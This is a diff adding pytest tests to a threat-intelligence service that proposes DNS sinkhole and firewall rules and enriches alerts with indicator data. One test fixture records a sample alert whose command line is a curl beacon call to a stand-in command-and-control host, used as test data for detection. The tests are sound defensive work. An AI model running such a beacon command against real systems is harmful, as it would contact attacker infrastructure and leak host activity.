@@ -221,6 +221,41 @@ async def test_enrichment_creates_alert_and_draft_firewall_proposal_with_dedupe(
 
 
 @pytest.mark.asyncio
+async def test_sinkhole_dns_proposal_dedupe_respects_action(db_session):
+    import uuid
+
+    domain = f"sinkhole-{uuid.uuid4().hex[:10]}.example"
+    await sentinelx.save_cached_report(db_session, "domain", domain, _vt_domain(4, 0))
+    await db_session.commit()
+    verdict, _ = await sentinelx.enrich_domain(db_session, domain, fetch_missing=False)
+    assert verdict["label"] == "malicious"
+    rule = {
+        **sentinelx._DEFAULT_BY_ID["SX-DOMAIN-MALICIOUS"],
+        "dns_action": "sinkhole",
+    }
+    first, outcome, note = await sentinelx._propose_rule(
+        db_session, rule, verdict, agent_id=None, source_alert_id=None, role=None,
+    )
+    await db_session.flush()
+    assert first is not None and outcome == "proposed" and note is None
+    assert first.action == "sinkhole"
+    second, outcome2, note2 = await sentinelx._propose_rule(
+        db_session, rule, verdict, agent_id=None, source_alert_id=None, role=None,
+    )
+    await db_session.commit()
+    assert second is not None and second.id == first.id
+    assert outcome2 == "duplicate" and note2 is None
+    rows = (await db_session.execute(
+        select(PolicyRule).where(
+            PolicyRule.value == domain,
+            PolicyRule.provider == "dns_sinkhole",
+            PolicyRule.action == "sinkhole",
+        )
+    )).scalars().all()
+    assert len(rows) == 1
+
+
+@pytest.mark.asyncio
 async def test_flow_verdicts_propose_dns_and_firewall_only_from_cached_intel(
     db_session, test_agent, monkeypatch,
 ):
@@ -302,3 +337,88 @@ async def test_sentinelx_api_lists_verdicts_and_proposals_with_target_label(
     assert match["state"] == "proposed" and match["target_label"] == "test-host"
     assert match["provider"] == "aegis_agent"
     assert match["ticket_ref"] == "SENTINELX:SX-IP-MALICIOUS"
+
+
+@pytest.mark.asyncio
+async def test_enrichment_propagates_indicator_fields_and_notifies(
+    db_session, test_agent, monkeypatch,
+):
+    from app.database.models import ThreatReport
+    from app.services import alert_enrichment, telegram_notifier
+
+    async def allow(key, ttl):
+        return True
+
+    monkeypatch.setattr(sentinelx, "_claim_cooldown", allow)
+    ip = "45.33.32.158"
+    digest = "b" * 64
+    verdict = sentinelx.evaluate_ip_report(ip, _vt_ip(15, 0, 3, 2, abuse=80))
+    verdict["indicator"] = ip
+    verdict["indicator_type"] = "ip"
+    data = _vt_ip(15, 0, 3, 2, abuse=80)
+    data["target"] = ip
+
+    async def fake_enrich_ip(db, value, fetch_missing=True):
+        return verdict, data
+
+    async def fake_report(alert, osint_data):
+        return {"summary": "mock", "confidence": "medium",
+                "recommended_actions": [], "detailed_analysis": ""}
+
+    notified = []
+    published = []
+
+    async def fake_notify(db, alert):
+        notified.append(alert)
+
+    monkeypatch.setattr(sentinelx, "enrich_ip", fake_enrich_ip)
+    monkeypatch.setattr(alert_enrichment, "generate_threat_report", fake_report)
+    monkeypatch.setattr(telegram_notifier, "notify_alert", fake_notify)
+    monkeypatch.setattr(
+        "app.services.alert_bus.publish_alert",
+        lambda alert: published.append(alert),
+        raising=False,
+    )
+
+    class _SessionContext:
+        async def __aenter__(self):
+            return db_session
+
+        async def __aexit__(self, *exc):
+            return False
+
+    monkeypatch.setattr(alert_enrichment, "AsyncSessionLocal", lambda: _SessionContext())
+
+    alert = Alert(
+        agent_id=test_agent.agent_id,
+        severity="HIGH",
+        process_name="curl.exe",
+        event_type="PROCESS_CREATED",
+        description="outbound connection",
+        evidence={
+            "dst_ip": ip,
+            "process": {"cmdline": "curl https://c2.evil.example/beacon"},
+            "artifact": {"sha256": digest},
+        },
+    )
+    db_session.add(alert)
+    await db_session.commit()
+
+    await alert_enrichment.enrich_alert(alert.id)
+    await db_session.commit()
+
+    rows = (await db_session.execute(
+        select(Alert).where(Alert.event_type == "sentinelx_ip_verdict")
+    )).scalars().all()
+    assert rows
+    sentinel_alert = rows[-1]
+    assert sentinel_alert.evidence["context"]["indicator_fields"] == ["evidence.dst_ip"]
+    assert sentinel_alert.evidence["context"]["source_command_line"].startswith("curl https://")
+    assert any(item.id == sentinel_alert.id for item in notified)
+    assert any(item.id == sentinel_alert.id for item in published)
+    report = (await db_session.execute(
+        select(ThreatReport).where(ThreatReport.alert_id == alert.id)
+    )).scalars().first()
+    assert report is not None
+    assert "evidence.dst_ip" in report.osint_data["_extraction"]["indicator_fields"]
+    assert digest in report.osint_data["_extraction"]["hashes"]
